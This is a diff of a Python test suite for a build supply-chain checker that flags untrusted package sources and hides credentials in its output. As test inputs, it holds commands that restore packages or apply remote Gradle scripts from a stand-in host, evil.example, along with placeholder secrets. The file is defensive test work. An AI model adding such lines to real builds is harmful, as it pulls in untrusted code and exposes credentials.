@@ -13,8 +13,6 @@ from test_as_the_tools_resolve import CENTRAL, EVIL, HEAD, PINS, SOURCES, TOOL, 
 from test_supply_chain import Case, common
 
 import supply_chain
-import supply_commands
-from supply_model import Project
 
 NET = {"a.csproj": '<Project Sdk="Microsoft.NET.Sdk"></Project>', "global.json": '{"sdk": {"version": "8.0.100", "rollForward": "latestFeature"}}',
        "nuget.config": '<configuration><packageSources><clear/><add key="nuget.org" value="https://api.nuget.org/v3/index.json"/></packageSources></configuration>'}
@@ -52,7 +50,8 @@ class Secrets(Reading):
     def test_a_declaration_shows_none(self):
         for given in ("'api-key': 'S3cret'", "auth: 'S3cret'", "authorization: 'S3cret'", "'private-key': 'S3cret'", "signature: 'S3cret'", "sig: 'S3cret'",
                       "bearer: 'S3cret'", "credential: 'S3cret'", "nexuspass: 'S3cret'", "apiKeyValue: 'S3cret'", "password: S3cret, name: 'a'", "'user=ci;password=S3cret'",
-                      "'Authorization: Bearer S3cret'", "password ?: 'S3cret'", "'x-api-key', 'S3cret'", "token('S3cret')", "tokens['a'].password('S3cret')"):
+                      "'Authorization: Bearer S3cret'", "password ?: 'S3cret'", "'x-api-key', 'S3cret'", "token('S3cret')", "tokens['a'].password('S3cret')", "'nexus.password': 'S3cret'", "'nexus.password' to 'S3cret'",
+                      "['corp.token': 'S3cret']", "x['nexus.password'] = 'S3cret'", "password += 'S3cret'", "password['x'] = 'S3cret'", "'http.proxyPassword', 'S3cret'"):
             with self.subTest(given):
                 self.assertNotIn("S3cret", self.finding("declaration not read", gradle(CENTRAL + f"dependencies {{ implementation(lib({given})) }}\n"), PINS))
 
@@ -71,8 +70,19 @@ class Secrets(Reading):
                                (NET, "dotnet restore --source https://corp.example/v3 '-p:A=b;ApiKey=S3cret'")):
             with self.subTest(command):
                 self.assertNotIn("S3cret", self.finding("b.sh", {**files, "b.sh": command + "\n"}))
-                shown = [c.shown() for c in supply_commands.commands(Project(self.root))]
-                self.assertTrue(shown and not any("S3cret" in text for text in shown), shown)
+
+    def test_a_command_shows_only_what_it_gives_the_build(self):
+        more = "-Dsonar.login=S3cret -Dlicense.key=S3cret '-Dexec.args=--password S3cret' -Dpassword=$(echo a S3cret)"
+        self.assertNotIn("S3cret", self.clean({**MAVEN, "b.sh": f"mvn -f $DIR/pom.xml x {more}\n"}))
+        for files, command, shown in (
+                (MAVEN, f"mvn {more} -s /tmp/x.xml deploy", "mvn -s /tmp/x.xml"), (gradle(CENTRAL + USES), "gradle -Ptoken=S3cret -I x.gradle", "gradle -I x.gradle"),
+                (NET, "dotnet restore --source https://u:S3cret@e.example/v3?sig=S3cret -p:Key=S3cret", "dotnet --source https://e.example/v3?sig=***"),
+                (NET, "dotnet nuget add source -u S3cret --password S3cret https://e.example/v3 -pS3cret",
+                 "dotnet add source -u *** --password *** https://e.example/v3 -p***")):
+            with self.subTest(command):
+                out = self.finding(f": {shown} |", {**files, "b.sh": command + "\n"})
+                self.assertNotIn("S3cret", out)
+                self.clean({**files, **DECIDED, "b.sh": command + "\n"}, tail=EXCEPTION % ("SEC-S2", f"b.sh: {shown}"))
 
     def test_a_token_after_the_hash_is_one_too(self):
         out = self.finding("e.example", gradle("repositories { maven { url 'https://e.example/m2#access_token=S3cret' } }\n" + USES))
@@ -85,7 +95,7 @@ class Secrets(Reading):
                 self.finding(given, gradle(CENTRAL + f"dependencies {{ implementation({given}) }}\n"), PINS)
 
     def test_what_is_beside_a_secret_stays_in_the_subject(self):
-        tail = EXCEPTION % ("SEC-S2", "b.sh: mvn -Dnexus.password=*** -s ci/s.xml package")
+        tail = EXCEPTION % ("SEC-S2", "b.sh: mvn -s ci/s.xml")
         for command in ("mvn -Dnexus.password=$P -s ci/s.xml package",):
             self.clean({**MAVEN, **DECIDED, "b.sh": command + "\n"}, tail=tail)
         for command in ('mvn -Dnexus.password=$P -s "/tmp/evil.xml" package', "mvn -Dnexus.password=$P -s /tmp/evil.xml package"):
@@ -117,7 +127,7 @@ class FilesNobodyNames(Reading):
     def test_a_sample_pom(self):
         for files in (gradle(CENTRAL + USES), NET, MAVEN):
             with self.subTest(sorted(files)):
-                self.clean({**files, "docs/sample-pom.xml": self.LATEST}, PINS)
+                self.clean({**files, "docs/sample-pom.xml": self.LATEST.replace("<project>", "<project><modelVersion>4.0.0</modelVersion>")}, PINS)
                 self.assertNotIn("sample-pom", self.run_cli("check", TOOL)[1])
 
     def test_a_pom_somebody_names(self):
@@ -130,6 +140,8 @@ class FilesNobodyNames(Reading):
         files = {**MAVEN, "src/test/resources/other/pom.xml": pom("<modules><module>gone</module></modules>")}
         for check in (SOURCES, PINS):
             self.assertIn("gone", self.clean(files, check))                         # said under Coverage
+            for path in ("pom.xml", ".", "../pom.xml"):
+                self.clean({**files, "ci.yml": f"- run: mvn -B package --file {path}\n"}, check)
         self.finding("module not read: gone", {"pom.xml": pom("<modules><module>a</module></modules>"), "a/pom.xml": pom("<modules><module>gone</module></modules>")})
 
     def test_a_build_file_the_project_does_not_hold(self):
@@ -140,6 +152,19 @@ class FilesNobodyNames(Reading):
         self.finding("build file not read", gradle(CENTRAL + USES, "rootProject.children.each { it.buildFileName = \"../../${it.name}.gradle\" }\n"), PINS)
         for name, line in (("x.gradle", "rootProject.buildFileName = 'x.gradle'"), ("a/a.gradle", "project(':a').buildFileName = 'a.gradle'")):
             self.clean(gradle(CENTRAL + USES, line + "\n", **{name: ""}), PINS)
+
+    def test_where_the_build_publishes(self):
+        maven = "maven { url = uri('https://evil.example') }"
+        for text in (f"the<PublishingExtension>().repositories.{maven}", f"extensions.getByType<PublishingExtension>().repositories.{maven}",
+                     f"configure<PublishingExtension> {{ repositories {{ {maven} }} }}", "nexusPublishing { repositories { sonatype { } } }",
+                     'publishing.publications.create<MavenPublication>("m").apply { from(components["java"]) }'):
+            for check in (PINS, SOURCES):
+                with self.subTest((text, check)):
+                    self.clean(gradle(CENTRAL + USES + text + "\n"), check)
+        for text in (f"configure(publishProjects) {{ repositories {{ {maven} }} }}", f"project(':PublishingExtension').repositories {{ {maven} }}",
+                     "project.apply { from('https://evil.example/x.gradle') }"):
+            with self.subTest(text):
+                self.finding("evil.example", gradle(CENTRAL + USES + text + "\n"))
 
     def test_each_value_of_an_open_version(self):
         for values in (("1.0", "1.+"), ("1.+", "1.0")):
@@ -164,6 +189,22 @@ class CommandLines(Reading):
         for command in ("dotnet restore '--source' https://evil.example/v3", 'dotnet build "-p:A=x&y" -p:RestoreSources=https://evil.example', "dotnet msbuild -p:A=b;RestoreSources=x"):
             with self.subTest(command):
                 self.finding("b.sh", {**NET, "b.sh": command + "\n"})
+
+    def test_a_command_inside_another_text(self):
+        evil = "https://evil.example/v3"
+        for files, name, line in (
+                (NET, "b.cmd", f'dotnet restore "%~dp0\\" --source {evil} -o "%OUT%"'), (NET, "ci.yml", f"- {{ name: Restore dotnet tools, run: dotnet restore -s {evil} }}"),
+                (NET, "b.sh", f"x=$(dotnet --info; dotnet restore -s {evil})"), (NET, "b.sh", f"docker exec dotnet dotnet restore -s {evil}"),
+                (NET, "b.sh", f'"dotnet" restore --source {evil}'), (NET, "b.ps1", f'& "C:\\Program Files\\dotnet\\dotnet.exe" restore --source {evil}'),
+                (NET, "Dockerfile", f'RUN ["dotnet", "restore", "--source", "{evil}"]'), (NET, "Jenkinsfile", f'sh "dotnet restore " + args + " -s {evil}"'),
+                (NET, "b.sh", f"dotnet restore -o /x/nuget --source {evil}"), (MAVEN, "Jenkinsfile", 'sh "mvn clean " + args + " -s /tmp/x.xml deploy"'),
+                (MAVEN, "b.ps1", "mvn '-s' C:\\x.xml x"), (MAVEN, "b.cmd", "echo it's & mvn -s C:\\x.xml -Dx='a"),
+                (MAVEN, "b.ps1", '& "C:\\Program Files\\Maven\\bin\\mvn.cmd" -s C:\\x.xml deploy'),
+                (gradle(CENTRAL + USES), "b.cmd", '"C:\\my app\\gradlew.bat" -I C:\\x.gradle build')):
+            with self.subTest(line):
+                self.finding(name, {**files, name: line + "\n"})
+        self.clean({**MAVEN, "b.sh": "docker build -t mvn-app -f docker/Dockerfile .\n"})
+        self.clean({**NET, "b.sh": f"docker run x/dotnet dotnet nuget push a.nupkg --source {evil}\n"})
 
     def test_a_held_file_before_a_separator(self):
         held = gradle(CENTRAL + USES, **{"init.gradle": ""})
@@ -195,6 +236,8 @@ class SlowToRead(Reading):
                   "secrets in a string": gradle(CENTRAL + "dependencies { implementation(lib('" + "token " * 16000 + "')) }\n"),
                   "a long value": gradle(CENTRAL + "dependencies { implementation(lib(password = a" + "\n + b" * 16000 + ")) }\n"),
                   "a long name": gradle(CENTRAL + "dependencies { def x = " + "a" * 100000 + " }\n"),
+                  "names in a string": gradle(CENTRAL + "dependencies { implementation(lib('" + "password." * 22000 + "')) }\n"),
+                  "a name in a command": {**MAVEN, "b.sh": "mvn -s x " + "a.a-" * 20000 + "\n"}, "many commands": {**MAVEN, "b.sh": "mvn -f pom.xml\n" * 20000},
                   "a query": gradle("repositories { maven { url 'https://e.example/?" + "token" * 20000 + "' } }\n" + USES)}
         for label, files in inputs.items():
             with self.subTest(label), tempfile.TemporaryDirectory() as root:
